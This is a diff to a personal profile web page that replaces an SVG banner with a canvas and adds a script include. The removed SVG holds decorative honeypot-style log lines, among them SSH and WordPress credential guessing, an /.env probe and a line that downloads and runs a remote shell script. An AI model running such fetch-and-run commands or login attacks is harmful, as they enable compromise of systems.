@@ -22,7 +22,7 @@ a:focus-visible{outline:2px solid var(--acc);outline-offset:2px;border-radius:4p
 .col{max-width:600px;margin:0 auto;border-left:1px solid var(--line);border-right:1px solid var(--line);min-height:100vh}
 
 /* profile card */
-.banner{height:170px;overflow:hidden;background:#1546b8}.banner svg{display:block;width:100%;height:100%}
+.banner{height:200px;overflow:hidden;background:#02030a}.banner canvas{display:block;width:100%;height:100%;object-fit:cover}
 .profile{padding:0 16px 14px;border-bottom:1px solid var(--line)}
 .top{display:flex;justify-content:space-between;align-items:flex-end;margin-top:-56px}
 .top img{width:112px;height:112px;border-radius:50%;border:4px solid var(--bg);object-fit:cover;background:var(--card);position:relative;z-index:2}
@@ -102,7 +102,7 @@ body{font-size:15px;line-height:1.45}
 .stats{display:flex;flex-wrap:wrap;gap:4px 16px;margin-top:10px;font-size:.92rem;color:var(--mute)}
 .stats b{color:var(--fg)}
 .bt{color:var(--acc);font-weight:600}
-.banner svg{animation:drift 18s ease-in-out infinite alternate}
+
 @keyframes drift{from{transform:scale(1)}to{transform:scale(1.06) translateX(-8px)}}
 .post.pinned .body{position:relative}
 .post.pinned .text{background:linear-gradient(135deg,rgba(31,111,235,.18),rgba(137,87,229,.14));border:1px solid rgba(88,166,255,.35);border-radius:16px;padding:12px 14px;margin-top:6px;box-shadow:0 0 28px rgba(31,111,235,.18)}
@@ -127,46 +127,14 @@ body{font-size:15px;line-height:1.45}
 .tiles img{display:block;width:16px;height:16px}
 .tiles span{transition:transform .15s}
 .tiles span:hover{transform:translateY(-2px)}
-@media (prefers-reduced-motion:reduce){.banner svg,.cur{animation:none}}
+@media (prefers-reduced-motion:reduce){.cur{animation:none}}
 </style>
 </head>
 <body>
 <main class="col">
 
 <section class="profile-wrap">
-  <div class="banner" aria-hidden="true">
-<svg viewBox="0 0 600 200" preserveAspectRatio="xMidYMid slice" xmlns="http://www.w3.org/2000/svg">
-  <defs>
-    <linearGradient id="g" x1="0" y1="0" x2="1" y2="1"><stop offset="0" stop-color="#0b2a6b"/><stop offset=".55" stop-color="#1546b8"/><stop offset="1" stop-color="#1f6feb"/></linearGradient>
-    <pattern id="grid" width="24" height="24" patternUnits="userSpaceOnUse"><path d="M24 0H0V24" fill="none" stroke="#ffffff" stroke-opacity=".06"/></pattern>
-    <g id="paw" fill="#ffffff"><ellipse cx="0" cy="6" rx="6" ry="5"/><circle cx="-6" cy="-3" r="2.4"/><circle cx="-2" cy="-7" r="2.4"/><circle cx="3" cy="-7" r="2.4"/><circle cx="7" cy="-3" r="2.4"/></g>
-  </defs>
-  <rect width="600" height="200" fill="url(#g)"/>
-  <rect width="600" height="200" fill="url(#grid)"/>
-  <g font-family="ui-monospace,SFMono-Regular,Menlo,monospace" font-size="9.5" fill="#cfe0ff" fill-opacity=".28">
-    <text x="300" y="26">sshd: Failed password for root from 203.0.113.41 port 52114</text>
-    <text x="318" y="42">sshd: Invalid user admin from 198.51.100.7</text>
-    <text x="296" y="58">POST /wp-login.php 200 "log=admin&amp;pwd=123456"</text>
-    <text x="330" y="74">session: wget http://x/bins.sh; chmod +x; ./bins.sh</text>
-    <text x="306" y="90">sshd: Failed password for ubuntu from 192.0.2.88</text>
-    <text x="322" y="106">GET /.env 404</text>
-    <text x="300" y="122">honeypot: session recorded, 41 commands</text>
-  </g>
-  <g stroke="#9cc0ff" stroke-opacity=".35" stroke-width="1" fill="none">
-    <path d="M40 150 L110 118 L180 140 L250 96"/><path d="M110 118 L150 70 L250 96"/>
-  </g>
-  <g fill="#9cc0ff" fill-opacity=".7">
-    <circle cx="40" cy="150" r="3"/><circle cx="110" cy="118" r="3"/><circle cx="180" cy="140" r="3"/><circle cx="250" cy="96" r="4"/><circle cx="150" cy="70" r="3"/>
-  </g>
-  <g fill-opacity=".22">
-    <use href="#paw" transform="translate(400 172) rotate(70)"/>
-    <use href="#paw" transform="translate(440 156) rotate(70)"/>
-    <use href="#paw" transform="translate(480 174) rotate(70)"/>
-    <use href="#paw" transform="translate(520 158) rotate(70)"/>
-    <use href="#paw" transform="translate(560 176) rotate(70)"/>
-  </g>
-</svg>
-</div>
+  <div class="banner" aria-hidden="true"><canvas id="bh" width="1200" height="400"></canvas></div>
   <div class="profile">
     <div class="top">
       <img src="avatar.png" class="avi" alt="Sunny with his Labrador Cooper">
@@ -350,5 +318,6 @@ document.querySelectorAll('img.avi').forEach(function(i){i.onerror=function(){i.
   });
 })();
 </script>
+<script src="bh.js"></script>
 </body>
 </html>
